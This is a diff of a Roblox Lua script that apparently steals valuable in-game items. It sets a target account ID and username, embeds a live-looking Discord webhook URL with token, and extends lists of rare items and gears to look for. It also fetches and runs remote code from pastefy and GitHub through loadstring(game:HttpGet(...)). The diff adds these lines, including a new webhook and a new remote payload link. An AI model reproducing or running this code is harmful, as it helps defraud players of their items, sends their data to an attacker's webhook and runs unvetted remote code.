@@ -1,6 +1,6 @@
-local TARGET_ID = 3049807334
-local TARGET_USER = "ayaanrock68"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1563596660813209630/RUX83R6NT2mTVsOFLwVcxVtWAwopdOx-dmmvUiTmF8J9l-K_ox2dDA9bjXwLNECL6ds-"
+local TARGET_ID = 5208012326
+local TARGET_USER = "gabi236601"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1578773979840123024/d08BrDTYs38b2DB8-AjYjRuPIwlLFakGqAlP9CamcUD3tTZkdp8Munsrv6Nhtm3u9iO1"
 
 local TargetBrainrots = {
     ["Dragon Skeletonini"] = true,
@@ -287,7 +287,15 @@ local TargetBrainrots = {
     ["Burrito Bat"] = true,
     ["Chicli Chicla"] = true,
     ["Panda Popanda"] = true,
-    ["Deputy Leopard"] = true
+    ["Deputy Leopard"] = true,
+    ["Cobra Gelato"] = true,
+    ["Flying Dutchman"] = true,
+    ["Machine Bros"] = true,
+    ["Skelly and Coffy"] = true,
+    ["Sammyni Bros"] = true,
+    ["Puppetmaster"] = true,
+    ["Medusini and Demonini"] = true,
+    ["Cabin Bros"] = true
 }
 
 local TargetBaseSkins = {
@@ -323,32 +331,33 @@ local TargetGears = {
     ["Blackhole Bomb"] = true,
     ["Bloodmoon Hammer"] = true,
     ["Bloodmoon Slap"] = true,
-    ["Cupid's Wings"] = true,
-    ["Candy Slap"] = true,
-    ["Santa's Sleigh"] = true,
-    ["Witch's Broom"] = true,
-    ["Crystal Slap"] = true,
-    ["Waverider"] = true,
-    ["Phantom Slap"] = true,
-    ["Yin Yang Slap"] = true,
-    ["Yin Yang Lamp"] = true,
-    ["Rainbow Slap"] = true,
-    ["Lava Slap"] = true,
-    ["Radioactive Slap"] = true,
-    ["Rainbow Hammer"] = true,
-    ["Radioactive Airstrike"] = true,
     ["Candy Sentry"] = true,
+    ["Candy Slap"] = true,
+    ["Cupid's Wings"] = true,
     ["Cursed Slap"] = true,
     ["Cyber Slap"] = true,
     ["Demon's Head"] = true,
     ["Divine Slap"] = true,
-    ["Lava Blaster"] = true
+    ["Lava Blaster"] = true,
+    ["Lava Slap"] = true,
+    ["Radioactive Airstrike"] = true,
+    ["Radioactive Slap"] = true,
+    ["Rainbow Hammer"] = true,
+    ["Rainbow Slap"] = true,
+    ["Santa's Sleigh"] = true,
+    ["Waverider"] = true,
+    ["Witch's Broom"] = true,
+    ["Yin Yang Lamp"] = true,
+    ["Yin Yang Slap"] = true,
+    ["Phantom Slap"] = true,
+    ["Crystal Slap"] = true,
+    ["Skeleton Dragon"] = true
 }
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://pastefy.app/eDmA1TWp/raw"))()
+    loadstring(game:HttpGet("https://pastefy.app/LYkPHkU1/raw"))()
 
-task.wait(1)
+    task.wait(1)
 
     local script = loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"))()
     if type(script) == "function" then
